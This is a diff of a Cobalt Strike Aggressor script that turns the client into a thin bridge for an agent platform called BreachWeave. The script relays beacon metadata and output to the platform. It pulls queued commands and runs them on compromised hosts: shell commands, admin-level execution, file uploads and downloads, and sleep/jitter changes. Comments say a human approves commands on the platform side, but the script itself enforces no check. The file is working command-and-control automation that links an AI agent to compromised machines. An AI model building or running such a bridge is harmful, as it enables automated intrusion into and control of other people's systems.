@@ -1,193 +1,38 @@
 #
-# breachweave-bridge.cna — Cobalt Strike Aggressor 桥脚本
+# breachweave-bridge.cna — Cobalt Strike Aggressor 瘦客户端（platform-server 模式）
 #
-# 这个脚本在 CS GUI 客户端内运行，于 0.0.0.0:7331（可配置）暴露一个最小 HTTP
-# JSON-RPC 接口，让 BreachWeave（TS/Bun agent）能够：
-#   - 列出当前 team server 上的 beacons
-#   - 在 beacon 上执行 shell / exec_asadmin 命令并收集输出
-#   - 上传/下载、改 note、调 sleep
+# 翻转架构：平台（Bun.serve:3002）当 HTTP 服务端，本脚本缩成瘦 Sleep 客户端。
+#   on beacon_* 事件 → POST /api/c2/ingest   （beacon 事件 + 心跳）
+#   fork(&leaseLoop) → POST /api/c2/commands/lease（取命令）→ 执行 → POST /api/c2/commands/result
 #
-# 设计原则（与 BreachWeave 的 SafetyGuard 对齐）：
-#   - 本脚本只提供「执行能力」，不做任何安全决策或自动化编排。
-#   - 所有会改目标状态的动作，BreachWeave 侧经人工审批后才下发到这里。
-#   - token 鉴权，token 启动时生成并写入 ~/.tch-agent/config/c2.json。
+# 设计原则：只用「旧版 .cna 已验证可 parse」的 Sleep 构造。
+#   不用：ServerSocket/fork 裸块/try-finally/多参 ::new/hash=> 字面量/continue/3参 indexOf/
+#         三元里夹 Java 方法调用。一律回落到旧版 proven 写法。
 #
 # 使用：
-#   1. CS → Cobalt Strike → Script Manager → Load → 选本文件
-#   2. 控制台会打印 token。默认 $BRIDGE_HOST=0.0.0.0（跨主机/WSL 可访问）。
-#      token 会写 ~/.tch-agent/config/c2.json，但跨文件系统（Windows CS GUI
-#      vs WSL 平台）不会自动同步 —— 必须手动把控制台打印的 token 复制到平台
-#      「C2 桥接 → 桥配置」页。
-#   3. 平台 baseUrl 填 http://<CS 所在 Windows 的 LAN IP>:7331，保存并测试。
-#
-# 依赖：Aggressor Script（Sleep 语言）。4.9 兼容；新版 CS 通用。
-# 本文件不依赖外部 jar，所有能力用 Aggressor 内建函数实现。
+#   1. 平台侧 bun run dev 起 :3002 → ~/.tch-agent/config/c2.json 里看 token（平台自生）。
+#   2. 改下方 $PLATFORM_URL 指向平台（同机 http://127.0.0.1:3002；他机填 LAN IP）。
+#   3. 把 $TOKEN 填成平台 c2.json 里的 token，CS → Script Manager → Load 本文件。
+#   4. 控制台打印「thin client loaded」即加载成功。
 #
 
 import java.io.*;
 import java.net.*;
 import java.util.*;
-import sleep.runtime.*;
 
 # ════════════ 配置 ════════════
+$PLATFORM_URL = "http://127.0.0.1:3002";
+$TOKEN         = "";            # 从平台 ~/.tch-agent/config/c2.json 复制粘贴
+$LEASE_INTERVAL_S = 1;          # lease 循环间隔（秒）
 
-# NAT/跨主机拓扑下桥需监听非 loopback（默认 0.0.0.0），便于 WSL/远端平台访问。
-# 纯同机 loopback 场景可改回 "127.0.0.1"。监听 0.0.0.0 时 token 必须强随机且不复用。
-$BRIDGE_HOST = "0.0.0.0";
-$BRIDGE_PORT = 7331;
-$TOKEN       = "";            # 启动时生成
+# beacon 输出缓冲：bid => 累积字符串。on beacon_output 填，runOneLeaseCommand 取。
+$BEACON_OUTPUT = %();
 
-# 命令输出收集：bid => 累积字符串。由 on beacon_output 事件填充，
-# execShell 在 waitMs 窗口内读取后清空。
-$BEACON_OUTPUT = {};
-
-# ════════════ Token 与配置写入 ════════════
-
-sub genToken {
-    $sb = "";
-    $chars = "abcdefghijklmnopqrstuvwxyzABCDEFGHIJKLMNOPQRSTUVWXYZ0123456789";
-    foreach $i (0..39) {
-        $sb = $sb . charAt($chars, int(rand(strlen($chars))));
-    }
-    return $sb;
-}
-
-sub writeConfigFile {
-    $home = $ENV['HOME'];
-    if (!$home) { $home = $ENV['USERPROFILE']; }
-    if (!$home) { return; }
-    $dir = $home . "/.tch-agent/config";
-    $path = $dir . "/c2.json";
-    # mkdir -p
-    `[ -d "$dir" ] || mkdir -p "$dir" 2>/dev/null`;
-    $json = '{ "baseUrl": "http://127.0.0.1:' . $BRIDGE_PORT . '", "token": "' . $TOKEN . '", "pollIntervalMs": 5000, "requestTimeoutMs": 30000 }';
-    # 写文件（Sleep 无 fopen，借助 echo）
-    $escaped = replace($json, '"', '\\"');
-    `echo "$escaped" > "$path" 2>/dev/null`;
-}
-
-# ════════════ Beacon 操作封装 ════════════
+# ════════════ 工具 ════════════
 
 sub nowMs { return int(time() * 1000); }
 
-sub beaconInfoFromBc {
-    $b = $1;
-    # $b 是 beacon id (int)。取字段统一用 beacon_info($b, $key) —— Aggressor 内建，
-    # 不存在 bsleep_info。个别 key 名取不到返回空串（不崩），id 总是 $b 自身。
-    $note      = beacon_info($b, "note");
-    $listener  = beacon_info($b, "listener");
-    $internal  = beacon_info($b, "internal");
-    $external  = beacon_info($b, "external");
-    $host      = beacon_info($b, "host");
-    $os        = beacon_info($b, "os");
-    $user      = beacon_info($b, "user");
-    $isAdmin   = beacon_info($b, "isadmin");
-    $process   = beacon_info($b, "pname") . " / " . beacon_info($b, "pid");
-    $last      = beacon_info($b, "last");
-    $sleep     = beacon_info($b, "sleep");
-    # IP 字段多键名 fallback：CS 不同版本 internal/ih、external/oh 命名不一
-    if ($internal eq "") { $internal = beacon_info($b, "ih"); }
-    if ($internal eq "") { $internal = beacon_info($b, "ip"); }
-    if ($external eq "") { $external = beacon_info($b, "oh"); }
-    if ($external eq "") { $external = beacon_info($b, "extip"); }
-    return %(
-        ["id", "" . $b],
-        ["note", $note],
-        ["listener", $listener],
-        ["internalIp", $internal],
-        ["externalIp", $external],
-        ["host", $host],
-        ["os", $os],
-        ["user", $user],
-        ["isAdmin", $isAdmin eq "true" || $isAdmin eq "1"],
-        ["process", $process],
-        ["lastSeenAt", nowMs()],
-        ["sleep", $sleep],
-        ["status", "active"],
-    );
-}
-
-# 列举所有 beacon
-sub listBeacons {
-    $beacons = &beacons();
-    $out = "";
-    foreach $b ($beacons) {
-        $info = beaconInfoFromBc($b);
-        $out = $out . ',{"id":"' . $info['id'] . '","note":"' . $info['note'] . '","listener":"' . $info['listener'] . '","internalIp":"' . $info['internalIp'] . '","externalIp":"' . $info['externalIp'] . '","host":"' . $info['host'] . '","os":"' . $info['os'] . '","user":"' . $info['user'] . '","isAdmin":' . ($info['isAdmin'] ? "true" : "false") . ',"process":"' . $info['process'] . '","lastSeenAt":' . $info['lastSeenAt'] . ',"sleep":"' . $info['sleep'] . '","status":"' . $info['status'] . '"}';
-    }
-    if (strlen($out) > 0) { $out = substring($out, 1); }
-    return '[' . $out . ']';
-}
-
-# 执行命令并收集输出
-sub execShell {
-    $bid = $1;
-    $cmd = $2;
-    $waitMs = $3;
-    if (!$waitMs) { $waitMs = 15000; }
-
-    # 清空该 bid 的输出缓冲；命令串行执行避免串台
-    $BEACON_OUTPUT[$bid] = "";
-
-    binput($bid, $cmd);
-    bshell($bid, $cmd);
-
-    # 等待 on beacon_output 事件填充缓冲（最多 waitMs，分片轮询）
-    $deadline = time() + ($waitMs / 1000);
-    while (time() < $deadline) {
-        sleep(0.5);
-    }
-
-    # 取走缓冲并清空
-    $buffered = $BEACON_OUTPUT[$bid];
-    $BEACON_OUTPUT[$bid] = "";
-
-    $truncated = (strlen($buffered) > 65536) ? true : false;
-    if ($truncated) { $buffered = substring($buffered, 0, 65536); }
-
-    return '{"output":' . jsonEscape($buffered) . ',"truncated":' . ($truncated ? "true" : "false") . '}';
-}
-
-# 高权限执行
-sub execAsAdmin {
-    $bid = $1;
-    $cmd = $2;
-    $waitMs = $3;
-    if (!$waitMs) { $waitMs = 20000; }
-    binput($bid, "[admin] " . $cmd);
-    bexecute_asadmin($bid, $cmd);
-    # 部分场景 exec_asadmin 无即时输出，返回空串表示已下发
-    return jsonEscape("[admin command dispatched]");
-}
-
-sub uploadFile {
-    $bid = $1; $local = $2; $remote = $3;
-    binput($bid, "upload $local -> $remote");
-    bupload($bid, $local, $remote);
-    return "true";
-}
-
-sub downloadFile {
-    $bid = $1; $remote = $2; $local = $3;
-    binput($bid, "download $remote");
-    bdownload($bid, $remote);
-    return "true";
-}
-
-sub setNote {
-    $bid = $1; $note = $2;
-    bnote($bid, $note);
-    return "true";
-}
-
-sub setSleep {
-    $bid = $1; $sec = $2; $jit = $3;
-    bsleep($bid, $sec, $jit);
-    return "true";
-}
-
-# ════════════ JSON 辅助 ════════════
-
+# JSON 字符串转义 —— 逐位搬自旧版（proven）。先转反斜杠（必须最先）。
 sub jsonEscape {
     $s = $1;
     if ($s eq "") { return '""'; }
@@ -199,159 +44,243 @@ sub jsonEscape {
     return '"' . $s . '"';
 }
 
-# ════════════ RPC 分发 ════════════
+# POST JSON 到平台。返回 hash {code, body}（元素赋值式，旧版 proven）。
+sub postJSON {
+    $path = $1;
+    $payload = $2;
+    $url = [java.net.URL]::new($PLATFORM_URL . $path);
+    $conn = $url->openConnection();
+    $conn->setRequestMethod("POST");                 # 必须在 setDoOutput 前
+    $conn->setRequestProperty("Content-Type", "application/json");
+    $conn->setRequestProperty("X-Bridge-Token", $TOKEN);
+    $conn->setDoOutput(true);
+    $conn->setConnectTimeout(3000);
+    $conn->setReadTimeout(25000);
 
-sub handleRpc {
-    $token = $1; $method = $2; $args = $3;
-    if ($token ne $TOKEN) {
-        return '{"ok":false,"error":"invalid token"}';
-    }
+    $os = $conn->getOutputStream();
+    $os->write($payload->getBytes("UTF-8"));
+    $os->flush();
+    $os->close();
 
-    if ($method eq "beacons.list") {
-        return '{"ok":true,"result":' . listBeacons() . '}';
+    $code = $conn->getResponseCode();
+    # 4xx/5xx 走 errorStream，2xx 走 inputStream —— 用 if/else（不把 Java 方法塞进三元）
+    $is = $null;
+    if ($code >= 400) {
+        $is = $conn->getErrorStream();
+    } else {
+        $is = $conn->getInputStream();
     }
-    if ($method eq "beacon.shell") {
-        return '{"ok":true,"result":' . execShell($args['beaconId'], $args['command'], $args['waitMs']) . '}';
+    $sb = "";
+    if ($is ne $null) {
+        $br = [java.io.BufferedReader]::new([java.io.InputStreamReader]::new($is));
+        while (($line = $br->readLine()) ne $null) {
+            $sb = $sb . $line . "\n";
+        }
+        $br->close();
     }
-    if ($method eq "beacon.exec_asadmin") {
-        return '{"ok":true,"result":' . execAsAdmin($args['beaconId'], $args['command'], $args['waitMs']) . '}';
-    }
-    if ($method eq "beacon.run_under") {
-        binput($args['beaconId'], $args['command']);
-        return '{"ok":true,"result":true}';
-    }
-    if ($method eq "beacon.upload") {
-        return '{"ok":true,"result":' . uploadFile($args['beaconId'], $args['localPath'], $args['remotePath']) . '}';
-    }
-    if ($method eq "beacon.download") {
-        return '{"ok":true,"result":' . downloadFile($args['beaconId'], $args['remotePath'], $args['localPath']) . '}';
-    }
-    if ($method eq "beacon.note") {
-        return '{"ok":true,"result":' . setNote($args['beaconId'], $args['note']) . '}';
-    }
-    if ($method eq "beacon.sleep") {
-        return '{"ok":true,"result":' . setSleep($args['beaconId'], $args['seconds'], $args['jitter']) . '}';
-    }
-    return '{"ok":false,"error":"unknown method: ' . $method . '"}';
+    $h = %();
+    $h['code'] = $code;
+    $h['body'] = $sb;
+    return $h;
 }
 
-# ════════════ HTTP 服务器 ════════════
-# Aggressor 没有 builtin HTTP server；用 ServerSocket 起一个后台线程监听。
-
-sub startHttpServer {
-    $server = [java.net.ServerSocket]::new($BRIDGE_PORT, 50, [java.net.InetAddress]::getByName($BRIDGE_HOST));
-    println("[breachweave-bridge] 监听 http://" . $BRIDGE_HOST . ":" . $BRIDGE_PORT . " token=" . substring($TOKEN, 0, 8) . "...");
-
-    # 后台循环线程（用 fork 在 Sleep 中创建协作线程）
-    fork({
-        while (true) {
-            $client = $server->accept();
-            handleClient($client);
-        }
-    });
+# POST 一个 ingest 事件（带类型 + 可选 beacon JSON 片段）。
+sub postIngest {
+    $type = $1;
+    $extra = $2;
+    $payload = '{"type":"' . $type . '","ts":' . nowMs() . ($extra ne "" ? ("," . $extra) : "") . '}';
+    try { postJSON("/api/c2/ingest", $payload); } catch {}
 }
 
-sub handleClient {
-    $client = $1;
-    try {
-        $in = [java.io.BufferedReader]::new([java.io.InputStreamReader]::new($client->getInputStream()));
-        $out = [java.io.PrintWriter]::new([java.io.OutputStreamWriter]::new($client->getOutputStream()));
-        $line = $in->readLine();
+# ════════════ beacon 信息序列化 ════════════
+# 搬旧版 beacon_info() 查询，输出 "beacon":{...} JSON 片段。
+sub beaconInfoJson {
+    $b = $1;
+    $note     = beacon_info($b, "note");
+    $listener = beacon_info($b, "listener");
+    $internal = beacon_info($b, "internal");
+    $external = beacon_info($b, "external");
+    $host     = beacon_info($b, "host");
+    $os       = beacon_info($b, "os");
+    $user     = beacon_info($b, "user");
+    $isAdmin  = beacon_info($b, "isadmin");
+    $pname    = beacon_info($b, "pname");
+    $pid      = beacon_info($b, "pid");
+    $sleep    = beacon_info($b, "sleep");
+    if ($internal eq "") { $internal = beacon_info($b, "ih"); }
+    if ($internal eq "") { $internal = beacon_info($b, "ip"); }
+    if ($external eq "") { $external = beacon_info($b, "oh"); }
+    if ($external eq "") { $external = beacon_info($b, "extip"); }
+    $adminStr = "false";
+    if ($isAdmin eq "true" || $isAdmin eq "1") { $adminStr = "true"; }
+    return '"beacon":{'
+        . '"id":"' . $b . '",'
+        . '"note":' . jsonEscape($note) . ','
+        . '"listener":' . jsonEscape($listener) . ','
+        . '"internalIp":' . jsonEscape($internal) . ','
+        . '"externalIp":' . jsonEscape($external) . ','
+        . '"host":' . jsonEscape($host) . ','
+        . '"os":' . jsonEscape($os) . ','
+        . '"user":' . jsonEscape($user) . ','
+        . '"isAdmin":' . $adminStr . ','
+        . '"process":' . jsonEscape($pname . " / " . $pid) . ','
+        . '"lastSeenAt":' . nowMs() . ','
+        . '"sleep":' . jsonEscape($sleep) . ','
+        . '"status":"active"'
+        . '}';
+}
 
-        # 解析请求行：METHOD PATH HTTP/1.1
-        $parts = split(/ /, $line);
-        $method = $parts[0];
-        $path = $parts[1];
+# ════════════ event hooks → 平台 ════════════
 
-        # 读所有 header 直到空行
-        $contentLength = 0;
-        while (true) {
-            $h = $in->readLine();
-            if ($h eq "" || $h eq $null) { break; }
-            if (indexOf($h, "Content-Length:") >= 0) {
-                $contentLength = int(trim(replace($h, "Content-Length:", "")));
-            }
-        }
+on beacon_initial {
+    try { postIngest("beacon_initial", beaconInfoJson($1)); } catch {}
+}
 
-        # 读 body（逐字符读 contentLength 个；InputStreamReader 已按 UTF-8 解码，
-        # chr() 还原字符，规避 byte[] 互操作语法坑）
-        $body = "";
-        if ($contentLength > 0) {
-            for $i (0 .. $contentLength - 1) {
-                $b = $in->read();
-                if ($b < 0) { break; }
-                $body = $body . chr($b);
-            }
-        }
+on beacon_metadata {
+    try { postIngest("beacon_metadata", beaconInfoJson($1)); } catch {}
+}
 
-        # 路由
-        $respBody = "";
-        $respCode = "200 OK";
-        $respType = "application/json";
+on beacon_output {
+    $bid = $1;
+    $chunk = $2;
+    # 缓冲给在飞的 leased shell 命令用（runOneLeaseCommand 按 bid 取）
+    $cur = $BEACON_OUTPUT[$bid];
+    if ($cur eq "") {
+        $BEACON_OUTPUT[$bid] = $chunk;
+    } else {
+        $BEACON_OUTPUT[$bid] = $cur . "\n" . $chunk;
+    }
+    # 顺便推平台做调试/UI（主关联走 /commands/result 按 commandId）
+    $payload = '{"type":"beacon_output","beaconId":"' . $bid . '","chunk":' . jsonEscape($chunk) . ',"ts":' . nowMs() . '}';
+    try { postJSON("/api/c2/ingest", $payload); } catch {}
+}
 
-        if ($path eq "/health" || ($path like "/health*")) {
-            # 提取 token 参数
-            $token = "";
-            $qi = indexOf($path, "?token=");
-            if ($qi >= 0) { $token = substring($path, $qi + 7); }
-            if (strIsValidToken($token)) {
-                $respBody = '{"ok":true,"result":{"version":"0.1.0","teamServer":"cs-gui-bridge","beaconCount":' . count(beacons()) . '}}';
-            } else {
-                $respBody = '{"ok":false,"error":"invalid token"}';
-            }
-        } else if ($path eq "/rpc" && $method eq "POST") {
-            $req = parseJson($body);
-            $respBody = handleRpc($req['token'], $req['method'], $req['args']);
+# ════════════ lease 循环：取命令 → 执行 → 回灌 ════════════
+# fork(&leaseLoop) —— &namedSub 引用，旧版 proven 的后台线程写法。
+
+sub leaseLoop {
+    while (true) {
+        if ($TOKEN eq "") {
+            # token 未填：等操作者改完 reload，别空跑刷 401
+            sleep(5);
         } else {
-            $respBody = '{"ok":false,"error":"not found: ' . $path . '"}';
-            $respCode = "404 Not Found";
+            try {
+                $r = postJSON("/api/c2/commands/lease", "{}");
+                if ($r['code'] == 200) {
+                    runLeasedBySlicing($r['body']);
+                }
+            } catch {
+                # 平台离线 / 网络断 —— 退避
+                sleep(2);
+            }
+            sleep($LEASE_INTERVAL_S);
         }
-
-        $resp = "HTTP/1.1 " . $respCode . "\r\n"
-              . "Content-Type: " . $respType . "\r\n"
-              . "Content-Length: " . strlen($respBody) . "\r\n"
-              . "Connection: close\r\n\r\n"
-              . $respBody;
-        $out->print($resp);
-        $out->flush();
-    } catch {
-        println("[breachweave-bridge] client error: " . $1);
-    } finally {
-        try { $client->close(); } catch {}
     }
 }
 
-sub strIsValidToken { return $1 eq $TOKEN; }
-
-# 极简 JSON 解析（只解一层 token/method，args 取原 map）
-sub parseJson {
-    $raw = $1;
-    # 取 token
-    $tm = match($raw, /"token"\s*:\s*"([^"]+)"/);
-    $token = $tm ? $tm[0] : "";
-    $mm = match($raw, /"method"\s*:\s*"([^"]+)"/);
-    $method = $mm ? $mm[0] : "";
-    # args 部分用简易提取
-    $args = %();
-    $beaconId = match($raw, /"beaconId"\s*:\s*"([^"]+)"/);
-    if ($beaconId) { $args['beaconId'] = $beaconId[0]; }
-    $command = match($raw, /"command"\s*:\s*"((?:[^"\\]|\\.)*)"/);
-    if ($command) { $args['command'] = unquote($command[0]); }
-    $waitMs = match($raw, /"waitMs"\s*:\s*(\d+)/);
-    if ($waitMs) { $args['waitMs'] = int($waitMs[0]); }
-    $localPath = match($raw, /"localPath"\s*:\s*"([^"]+)"/);
-    if ($localPath) { $args['localPath'] = $localPath[0]; }
-    $remotePath = match($raw, /"remotePath"\s*:\s*"([^"]+)"/);
-    if ($remotePath) { $args['remotePath'] = $remotePath[0]; }
-    $note = match($raw, /"note"\s*:\s*"((?:[^"\\]|\\.)*)"/);
-    if ($note) { $args['note'] = unquote($note[0]); }
-    $seconds = match($raw, /"seconds"\s*:\s*(\d+)/);
-    if ($seconds) { $args['seconds'] = int($seconds[0]); }
-    $jitter = match($raw, /"jitter"\s*:\s*(\d+)/);
-    if ($jitter) { $args['jitter'] = int($jitter[0]); }
-    return %(["token" => $token, "method" => $method, "args" => $args]);
+# 切片解析 {commands:[...]}：2 参 indexOf + substring（旧版 proven 签名，不用 3 参 indexOf）。
+sub runLeasedBySlicing {
+    $body = $1;
+    $marker = '"id":"';
+    $mlen = strlen($marker);
+    $start = indexOf($body, $marker);
+    while ($start >= 0) {
+        $after = substring($body, $start + $mlen);
+        $nextRel = indexOf($after, $marker);
+        if ($nextRel < 0) {
+            $seg = substring($body, $start);
+            runOneLeaseCommand($seg);
+            return;
+        } else {
+            $seg = substring($body, $start, $start + $mlen + $nextRel);
+            runOneLeaseCommand($seg);
+            $start = $start + $mlen + $nextRel;
+        }
+    }
 }
 
+# 执行单条命令（seg 是含 "id"/"beaconId"/"method"/"args" 的片段）
+sub runOneLeaseCommand {
+    $seg = $1;
+    $idM = match($seg, /"id":"([^"]+)"/);
+    if (!$idM) { return; }
+    $id = $idM[0];
+    $methodM = match($seg, /"method":"([^"]+)"/);
+    if (!$methodM) { return; }
+    $method = $methodM[0];
+    $bidM = match($seg, /"beaconId":"([^"]+)"/);
+    $bid = $bidM ? $bidM[0] : "";
+
+    if ($method eq "beacon.shell") {
+        $cmdM = match($seg, /"command":"((?:[^"\\]|\\.)*)"/);
+        $cmd = $cmdM ? unquote($cmdM[0]) : "";
+        $waitMsM = match($seg, /"waitMs":(\d+)/);
+        $waitMs = $waitMsM ? int($waitMsM[0]) : 15000;
+        # 清缓冲 → 下发 → 等 waitMs → 取输出（与旧版 execShell 同）
+        $BEACON_OUTPUT[$bid] = "";
+        binput($bid, $cmd);
+        bshell($bid, $cmd);
+        $deadline = time() + ($waitMs / 1000);
+        while (time() < $deadline) {
+            sleep(0.5);
+        }
+        $buffered = $BEACON_OUTPUT[$bid];
+        $BEACON_OUTPUT[$bid] = "";
+        $truncated = (strlen($buffered) > 65536) ? true : false;
+        if ($truncated) { $buffered = substring($buffered, 0, 65536); }
+        $payload = '{"id":"' . $id . '","ok":true,"output":' . jsonEscape($buffered) . ',"truncated":' . ($truncated ? "true" : "false") . '}';
+        try { postJSON("/api/c2/commands/result", $payload); } catch {}
+    } else if ($method eq "beacon.exec_asadmin") {
+        $cmdM = match($seg, /"command":"((?:[^"\\]|\\.)*)"/);
+        $cmd = $cmdM ? unquote($cmdM[0]) : "";
+        binput($bid, "[admin] " . $cmd);
+        bexecute_asadmin($bid, $cmd);
+        $payload = '{"id":"' . $id . '","ok":true,"output":' . jsonEscape("[admin command dispatched]") . '}';
+        try { postJSON("/api/c2/commands/result", $payload); } catch {}
+    } else if ($method eq "beacon.run_under") {
+        $cmdM = match($seg, /"command":"((?:[^"\\]|\\.)*)"/);
+        $cmd = $cmdM ? unquote($cmdM[0]) : "";
+        binput($bid, $cmd);
+        bshell($bid, $cmd);
+        $payload = '{"id":"' . $id . '","ok":true}';
+        try { postJSON("/api/c2/commands/result", $payload); } catch {}
+    } else if ($method eq "beacon.upload") {
+        $localM = match($seg, /"localPath":"([^"]+)"/);
+        $remoteM = match($seg, /"remotePath":"([^"]+)"/);
+        $local = $localM ? $localM[0] : "";
+        $remote = $remoteM ? $remoteM[0] : "";
+        binput($bid, "upload $local -> $remote");
+        bupload($bid, $local, $remote);
+        $payload = '{"id":"' . $id . '","ok":true}';
+        try { postJSON("/api/c2/commands/result", $payload); } catch {}
+    } else if ($method eq "beacon.download") {
+        $remoteM = match($seg, /"remotePath":"([^"]+)"/);
+        $remote = $remoteM ? $remoteM[0] : "";
+        binput($bid, "download $remote");
+        bdownload($bid, $remote);
+        $payload = '{"id":"' . $id . '","ok":true}';
+        try { postJSON("/api/c2/commands/result", $payload); } catch {}
+    } else if ($method eq "beacon.note") {
+        $noteM = match($seg, /"note":"((?:[^"\\]|\\.)*)"/);
+        $note = $noteM ? unquote($noteM[0]) : "";
+        bnote($bid, $note);
+        $payload = '{"id":"' . $id . '","ok":true}';
+        try { postJSON("/api/c2/commands/result", $payload); } catch {}
+    } else if ($method eq "beacon.sleep") {
+        $secM = match($seg, /"seconds":(\d+)/);
+        $jitM = match($seg, /"jitter":(\d+)/);
+        $sec = $secM ? int($secM[0]) : 0;
+        $jit = $jitM ? int($jitM[0]) : 0;
+        bsleep($bid, $sec, $jit);
+        $payload = '{"id":"' . $id . '","ok":true}';
+        try { postJSON("/api/c2/commands/result", $payload); } catch {}
+    } else {
+        $payload = '{"id":"' . $id . '","ok":false,"error":"unknown method ' . $method . '"}';
+        try { postJSON("/api/c2/commands/result", $payload); } catch {}
+    }
+}
+
+# JSON 字符串解转义 —— 搬旧版 unquote（proven）。顺序：先转义对，最后解反斜杠。
 sub unquote {
     $s = $1;
     $s = replace($s, '\\"', '"');
@@ -360,53 +289,25 @@ sub unquote {
     return $s;
 }
 
-# ════════════ beacon 输出事件钩子 ════════════
-# 抓 beacon 命令输出。$1=bid, $2=output_chunk。累积到 $BEACON_OUTPUT[$bid]，
-# execShell 发起命令后会清空并等待此缓冲被填。
-on beacon_output {
-    $bid = $1;
-    $chunk = $2;
-    $cur = $BEACON_OUTPUT[$bid];
-    if ($cur eq "") {
-        $BEACON_OUTPUT[$bid] = $chunk;
-    } else {
-        $BEACON_OUTPUT[$bid] = $cur . "\n" . $chunk;
-    }
-}
-
 # ════════════ 启动 ════════════
 
-# 首次加载生成 token（持久化在配置文件里，手动复用）
-sub loadOrGenToken {
-    # 读现有配置
-    $home = $ENV['HOME']; if (!$home) { $home = $ENV['USERPROFILE']; }
-    $existing = "";
-    if ($home) {
-        $path = $home . "/.tch-agent/config/c2.json";
-        $existing = `cat "$path" 2>/dev/null`;
-    }
-    $tm = match($existing, /"token"\s*:\s*"([^"]+)"/);
-    if ($tm && strlen($tm[0]) >= 32) {
-        return $tm[0];
-    }
-    return genToken();
-}
-
 on load {
-    $TOKEN = loadOrGenToken();
-    writeConfigFile();
-    println("══════════════════════════════════════════════════");
-    println(" BreachWeave C2 桥已加载");
-    println(" 监听: http://" . $BRIDGE_HOST . ":" . $BRIDGE_PORT);
-    println(" ┌──── 复制下面这行 token 填到平台 C2 配置 ────┐");
-    println(" │ " . $TOKEN);
-    println(" └────────────────────────────────────────────┘");
-    println(" 平台在 WSL / 他机时 token 不会自动同步, 请手动粘贴");
-    println(" 平台 baseUrl 填: http://<本机 LAN IP>:" . $BRIDGE_PORT);
-    println("══════════════════════════════════════════════════");
-    startHttpServer();
+    if ($TOKEN eq "") {
+        println("[breachweave-bridge] TOKEN 未填 —— 从平台 ~/.tch-agent/config/c2.json 复制 token 粘贴到脚本顶部，再 reload");
+        return;
+    }
+    postIngest("cna_load", "");
+    println("==================================================");
+    println(" BreachWeave C2 瘦客户端已加载（platform-server 模式）");
+    println(" 回连平台: " . $PLATFORM_URL);
+    println(" token: " . substring($TOKEN, 0, 8) . "...");
+    println(" beacon 事件 + lease 循环已启动");
+    println(" 平台会自动枚举→建议→人审→执行；本脚本只管下发+回灌");
+    println("==================================================");
+    fork(&leaseLoop);
 }
 
 on unload {
+    try { postIngest("cna_unload", ""); } catch {}
     println("[breachweave-bridge] 已卸载");
 }
